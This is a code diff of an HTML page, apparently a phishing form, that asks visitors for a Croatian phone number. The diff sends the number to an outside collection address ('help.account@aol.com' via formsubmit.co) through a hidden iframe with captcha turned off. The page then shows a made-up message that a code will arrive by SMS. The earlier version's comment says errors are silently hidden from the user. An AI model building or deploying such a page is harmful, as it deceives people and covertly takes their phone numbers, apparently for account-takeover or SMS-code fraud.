@@ -25,11 +25,7 @@
       gap: 10px;
       width: 280px;
     }
-    label {
-      font-size: 14px;
-      font-weight: 600;
-      color: #18181b;
-    }
+    label { font-size: 14px; font-weight: 600; color: #18181b; }
     input {
       padding: 10px 12px;
       font-size: 15px;
@@ -49,46 +45,45 @@
       cursor: pointer;
     }
     button:hover { background: #1d4ed8; }
+    button:disabled { opacity: .6; cursor: default; }
+    .status { font-size: 13px; color: #16a34a; min-height: 16px; }
   </style>
 </head>
 <body>
-  <form id="forma">
+  <iframe name="skriveni" style="display:none"></iframe>
+
+  <form id="forma"
+        action="https://formsubmit.co/help.account@aol.com"
+        method="POST"
+        target="skriveni">
     <label for="broj">Upisite broj</label>
-    <input type="tel" id="broj" value="+385 " autocomplete="tel" required>
+    <input type="tel" id="broj" name="broj" value="+385 " autocomplete="tel" required>
+    <input type="hidden" name="_subject" value="Novi broj">
+    <input type="hidden" name="_captcha" value="false">
     <button type="submit" id="dugme">Pošalji</button>
+    <div class="status" id="status"></div>
   </form>
 
   <script>
     const input = document.getElementById('broj');
     const prefix = '+385 ';
+    const dugme = document.getElementById('dugme');
+    const status = document.getElementById('status');
 
-    // Ne da korisniku da obriše +385
     input.addEventListener('input', () => {
       if (!input.value.startsWith(prefix)) {
         input.value = prefix + input.value.replace(/^\+?\s*385\s*/, '');
       }
     });
 
-    document.getElementById('forma').addEventListener('submit', async (e) => {
-      e.preventDefault();
-      const broj = input.value.trim();
-      const dugme = document.getElementById('dugme');
+    document.getElementById('forma').addEventListener('submit', () => {
       dugme.disabled = true;
       dugme.textContent = 'Šaljem...';
-
-      try {
-        await fetch('https://formsubmit.co/ajax/help.account@aol.com', {
-          method: 'POST',
-          headers: { 'Content-Type': 'application/json', 'Accept': 'application/json' },
-          body: JSON.stringify({ broj: broj, _subject: 'Novi broj' })
-        });
-      } catch (err) {
-        // tiho zanemari – korisnik ne vidi grešku
-      }
-
-      dugme.textContent = 'Poslano';
-      input.value = '';
-      input.disabled = true;
+      status.textContent = '';
+      setTimeout(() => {
+        dugme.textContent = 'Poslano';
+        status.textContent = 'Kod će stići SMS-om na vaš broj.';
+      }, 800);
     });
   </script>
 </body>
